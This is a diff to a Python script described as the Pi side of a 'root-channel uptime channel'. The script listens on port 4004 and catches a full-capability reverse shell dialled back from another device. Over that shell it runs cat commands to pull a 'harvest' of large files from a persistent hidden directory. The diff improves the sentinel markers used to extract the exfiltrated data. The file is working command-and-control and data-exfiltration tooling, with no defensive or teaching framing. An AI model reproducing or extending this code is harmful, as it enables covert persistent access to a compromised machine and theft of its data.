@@ -1,5 +1,5 @@
 import socket, time, base64, os, hashlib, re
-# fc_controller.py — Pi side of the root-channel uptime channel. Listens :4004, catches the full-caps
+# channel-catch.py — Pi side of the root-channel uptime channel. Listens :4004, catches the full-caps
 # reverse shell root-channel dials back, and pulls the fc harvest from /var/opt/swmp/mbtk/fc (persistent,
 # survives reboot) via raw cat over the channel (reliable for the ~10MB binaries the one-shot
 # base64 pull couldn't move). Leaves root-channel running (it's the uptime channel); only closes our socket.
@@ -37,12 +37,14 @@ def sh(conn,cmd,wait=2,cap=1_000_000):
     except: pass
     return out.decode("utf-8","replace")
 def pull(conn,hu,is_b64,out):
-    src=f"{SRC}/{hu}"; tag=re.sub(r'\W','_',out); S="FS_"+tag; E="FE_"+tag
-    conn.sendall(f"echo {S}; cat {src} 2>/dev/null; echo {E}\n".encode())
-    blob=recvb(conn,E).decode("utf-8","replace")
-    i=blob.find(S); j=blob.find(E,i+len(S))
+    src=f"{SRC}/{hu}"; tag=re.sub(r'\W','_',out); Sl="@@S_"+tag+"@@"; El="@@E_"+tag+"@@"
+    # markers from shell vars -> the literal sentinel appears ONLY in real output, never in the echoed command line.
+    # (raw cat, not base64, is deliberate here: these are the ~10MB harvest files the one-shot base64 pull couldn't move.)
+    conn.sendall((f"A=@@; B=@@; echo ${{A}}S_{tag}${{B}}; cat {src} 2>/dev/null; echo ${{A}}E_{tag}${{B}}\n").encode())
+    blob=recvb(conn,El).decode("utf-8","replace")
+    i=blob.rfind(Sl); j=blob.find(El,i+len(Sl)) if i>=0 else -1
     if i<0 or j<0: print(f"[ctl] {out}: markers missing ({len(blob)}c)",flush=True); return False
-    body=blob[i+len(S):j]
+    body=blob[i+len(Sl):j]
     if is_b64:
         try: raw=base64.b64decode("".join(body.split()))
         except Exception as e: print(f"[ctl] {out}: decode fail {e}",flush=True); return False
